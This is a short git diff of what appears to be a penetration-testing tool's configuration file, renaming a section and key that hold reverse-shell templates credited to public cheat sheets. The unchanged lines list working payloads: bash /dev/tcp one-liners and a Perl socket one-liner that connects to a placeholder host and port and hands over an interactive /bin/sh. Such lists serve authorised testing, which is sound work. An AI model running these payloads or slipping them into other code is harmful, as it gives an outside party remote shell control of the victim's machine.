@@ -17,9 +17,9 @@ recipe = [
 # thanks to:
 # https://www.revshells.com/
 # https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
-[revers]
+[payloads]
 selected = 1
-revers = [
+templates = [
     "bash -i >& /dev/tcp/%s/%s 0>&1",
     "bash -c \"bash -i >& /dev/tcp/%s/%s 0>&1\"",
     "perl -e 'use Socket;$i=\"%s\";$p=%s;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
